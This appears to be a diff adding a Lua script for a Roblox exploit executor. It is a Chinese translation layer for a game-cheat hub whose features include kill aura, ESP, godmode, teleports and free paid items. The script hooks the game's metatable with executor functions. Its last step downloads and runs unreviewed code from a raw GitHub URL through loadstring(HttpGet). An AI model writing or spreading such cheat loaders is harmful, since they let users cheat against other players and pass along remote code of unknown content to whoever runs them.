@@ -1,0 +1,251 @@
+local Translations = {
+    -- 界面标题与模块
+    ["BorenHub"] = "墨水汉化",
+    ["Ink Game | BorenHub"] = "墨水游戏 | 劳绿汉化",
+    ["Main"] = "主菜单",
+    ["Combat"] = "战斗",
+    ["Misc"] = "杂项",
+    ["Halloween"] = "万圣节",
+    ["UI Setting"] = "界面设置",
+    -- 功能分类
+    ["Autowin"] = "自动胜利",
+    ["Green Light Red Light"] = "红绿灯",
+    ["Hide and Seek"] = "捉迷藏",
+    ["Dalgona"] = "糖饼",
+    ["Tug of War"] = "拔河",
+    ["Jump Rope"] = "跳绳",
+    ["Glass Bridge"] = "玻璃桥",
+    ["Social"] = "交际",
+    ["Sky Squid"] = "最终战",
+    ["FinalDinner"] = "最后的晚餐",
+    ["Traitor"] = "反叛",
+    ["Aura"] = "光环",
+    ["Attachment"] = "附着",
+    ["Movement"] = "移动",
+    ["Automation"] = "自动化",
+    ["General"] = "一般",
+    ["KeepPlaying"] = "持续游玩",
+    ["Fun"] = "趣味功能",
+    ["Info & Credit"] = "信息与鸣谢",
+    ["Menu Setting"] = "菜单设置",
+    ["Config"] = "配置",
+    -- 具体功能
+    ["Auto Win"] = "自动胜利",
+    ["Win Instantly"] = "立即胜利",
+    ["Help Player"] = "帮助玩家",
+    ["Remove InjuredWalking"] = "移除受伤行走",
+    ["Troll Player"] = "整蛊玩家",
+    ["Kill Aura (Hiders)"] = "杀手光环（躲藏者）",
+    ["Kill spike"] = "杀死尖刺",
+    ["Remove Spike"] = "移除尖刺",
+    ["Teleport to Hider"] = "传送至躲藏者",
+    ["ESP hiders and seeker"] = "透视躲藏者与寻找者",
+    ["ESP Door"] = "透视门",
+    ["Complete Dalgona"] = "完成糖饼",
+    ["Free Lighter"] = "免费打火机",
+    ["AUTO PULL"] = "自动拉扯",
+    ["Teleport 100 Blocks Up"] = "向上传送100格",
+    ["Teleport 40 Blocks Down"] = "向下传送40格",
+    ["Auto Dodge"] = "自动躲避",
+    ["Teleport to End"] = "传送至终点",
+    ["Remove Rope"] = "移除绳子",
+    ["Highlight Glas"] = "高亮玻璃",
+    ["Legit Anti Fall"] = "合理防坠落",
+    ["Auto QTE Rage (Anti Stun)"] = "自动QTE暴怒（防眩晕）",
+    ["Rage QTE"] = "暴怒QTE",
+    ["Noclip"] = "穿墙",
+    ["Teleport to Room"] = "传送至房间",
+    ["Teleport to Safe Zone"] = "传送至安全区",
+    ["Auto Camlock Guard"] = "自动锁定守卫视角",
+    ["Bring Guard"] = "召唤守卫",
+    ["无限弹药"] = "无限弹药",
+    ["PlayableGuard feature"] = "可玩守卫功能",
+    ["Hitbox Expander(only g"] = "碰撞箱扩大（仅守卫）",
+    ["Hitbox Size"] = "碰撞箱大小",
+    ["Kill aura"] = "杀手光环",
+    ["Camlock Player / TP"] = "锁定玩家视角/传送",
+    ["Auto Weapon"] = "自动武器",
+    ["GodMode(risk ban + Use)"] = "上帝模式（有封禁风险+使用）",
+    ["Anti Ragdoll + No Stun"] = "防肢体瘫痪+无眩晕",
+    ["FOV Changer"] = "视野修改器",
+    ["FOV Value"] = "视野值",
+    ["Reset FOV to Default"] = "重置视野为默认",
+    ["玩家 Attach"] = "玩家附着",
+    ["Attach Range"] = "附着范围",
+    ["Movement Type"] = "移动类型",
+    ["Tween"] = "补间",
+    ["Tween Duration"] = "补间时长",
+    ["Stay Behind Target"] = "保持在目标后方",
+    ["Behind Distance"] = "后方距离",
+    ["Infinite Jump"] = "无限跳跃",
+    ["Walkspeed"] = "行走速度",
+    ["Walk Speed Value"] = "行走速度值",
+    ["Reset Walk Speed"] = "重置行走速度",
+    ["Auto Collect Flashbang"] = "自动收集闪光弹",
+    ["Auto Collect Bandage"] = "自动收集绷带",
+    ["FREE GUARD"] = "免费守卫",
+    ["Circle"] = "圆形",
+    ["Spawn as Guard"] = "以守卫身份生成",
+    ["Auto Farm Money (35s 2x)"] = "自动刷钱（35秒双倍）",
+    ["Auto Skip Dialogue"] = "自动跳过对话",
+    ["Auto Vote"] = "自动投票",
+    ["Vote Option"] = "投票选项",
+    ["Free Phantomstep"] = "免费幽灵步",
+    ["Free ParkourArtist"] = "免费跑酷艺术家",
+    ["Free Dash"] = "免费冲刺",
+    ["Anti Fling"] = "防肘击",
+    ["Anti Banana"] = "防香蕉",
+    ["Anti Stun"] = "防眩晕",
+    ["Anti Ragdoll"] = "防肢体瘫痪",
+    ["Auto reach"] = "自动延伸",
+    ["No Cooldown Proximity"] = "无冷却接近",
+    ["Anti Lag"] = "防延迟",
+    ["Free VIP (Visual)"] = "免费VIP（视觉）",
+    ["Enable Spectate"] = "启用观战",
+    ["Set Custom costume"] = "设置自定义服装",
+    ["Custom Win"] = "自定义胜利",
+    ["Set Custom Tag"] = "设置自定义标签",
+    ["Enter tag number (0-999)..."] = "输入标签编号(0-999)...",
+    ["Candy ESP"] = "糖果透视",
+    ["ESP Halloween Door"] = "万圣节门透视",
+    ["Select Door"] = "选择门",
+    ["Pumpkin"] = "南瓜",
+    ["Teleport to Selected Door"] = "传送至所选门",
+    ["BorenHub TEAM - Python / Lua"] = "劳绿汉化团队 - Python / Lua",
+    ["Thanks for using BorenHub!"] = "感谢使用劳绿汉化！",
+    ["Executor: Delta"] = "执行器: Delta",
+    ["JobId:"] = "任务ID:",
+    ["Copy JobId"] = "复制任务ID",
+    ["Copy discord"] = "复制Discord链接",
+    ["Custom Cursor"] = "自定义光标",
+    ["DPI Scale"] = "DPI缩放",
+    ["Menu Keybind"] = "菜单按键绑定",
+    ["RightShift"] = "右Shift",
+    ["Unload"] = "卸载",
+    -- 输入与按钮
+    ["Enter key for ink game"] = "输入墨水游戏密钥",
+    ["Here key"] = "在此输入密钥",
+    ["key get in discord"] = "在Discord获取密钥",
+    ["Submit"] = "提交",
+    ["Reset Key"] = "重置密钥",
+    ["Get Key"] = "获取密钥",
+    ["Search"] = "搜索",
+    ["Toggle"] = "切换",
+    ["Lock"] = "锁定",
+    -- 空占位符（保留用户后续补充）
+    [""] = "",
+    [""] = ""
+}
+
+local function translateText(text)
+    if not text or type(text) ~= "string" then return text end
+    
+    if Translations[text] then
+        return Translations[text]
+    end
+    
+    for en, cn in pairs(Translations) do
+        if text:find(en) then
+            return text:gsub(en, cn)
+        end
+    end
+    
+    return text
+end
+
+local function setupTranslationEngine()
+    local success, err = pcall(function()
+        local oldIndex = getrawmetatable(game).__newindex
+        setreadonly(getrawmetatable(game), false)
+        
+        getrawmetatable(game).__newindex = newcclosure(function(t, k, v)
+            if (t:IsA("TextLabel") or t:IsA("TextButton") or t:IsA("TextBox")) and k == "Text" then
+                v = translateText(tostring(v))
+            end
+            return oldIndex(t, k, v)
+        end)
+        
+        setreadonly(getrawmetatable(game), true)
+    end)
+    
+    if not success then
+        warn("元表劫持失败:", err)
+       
+        local translated = {}
+        local function scanAndTranslate()
+            for _, gui in ipairs(game:GetService("CoreGui"):GetDescendants()) do
+                if (gui:IsA("TextLabel") or gui:IsA("TextButton") or gui:IsA("TextBox")) and not translated[gui] then
+                    pcall(function()
+                        local text = gui.Text
+                        if text and text ~= "" then
+                            local translatedText = translateText(text)
+                            if translatedText ~= text then
+                                gui.Text = translatedText
+                                translated[gui] = true
+                            end
+                        end
+                    end)
+                end
+            end
+            
+            local player = game:GetService("Players").LocalPlayer
+            if player and player:FindFirstChild("PlayerGui") then
+                for _, gui in ipairs(player.PlayerGui:GetDescendants()) do
+                    if (gui:IsA("TextLabel") or gui:IsA("TextButton") or gui:IsA("TextBox")) and not translated[gui] then
+                        pcall(function()
+                            local text = gui.Text
+                            if text and text ~= "" then
+                                local translatedText = translateText(text)
+                                if translatedText ~= text then
+                                    gui.Text = translatedText
+                                    translated[gui] = true
+                                end
+                            end
+                        end)
+                    end
+                end
+            end
+        end
+        
+        local function setupDescendantListener(parent)
+            parent.DescendantAdded:Connect(function(descendant)
+                if descendant:IsA("TextLabel") or descendant:IsA("TextButton") or descendant:IsA("TextBox") then
+                    task.wait(0.1)
+                    pcall(function()
+                        local text = descendant.Text
+                        if text and text ~= "" then
+                            local translatedText = translateText(text)
+                            if translatedText ~= text then
+                                descendant.Text = translatedText
+                            end
+                        end
+                    end)
+                end
+            end)
+        end
+        
+        pcall(setupDescendantListener, game:GetService("CoreGui"))
+        local player = game:GetService("Players").LocalPlayer
+        if player and player:FindFirstChild("PlayerGui") then
+            pcall(setupDescendantListener, player.PlayerGui)
+        end
+        
+        while true do
+            scanAndTranslate()
+            task.wait(3)
+        end
+    end
+end
+
+task.wait(2)
+
+setupTranslationEngine()
+
+local success, err = pcall(function()
+--这下面填加载外部脚本
+loadstring(game:HttpGet("https://raw.githubusercontent.com/eikikrkr-ux/bypasok/refs/heads/main/ok"))()
+end)
+
+if not success then
+    warn("加载失败:", err)
+end
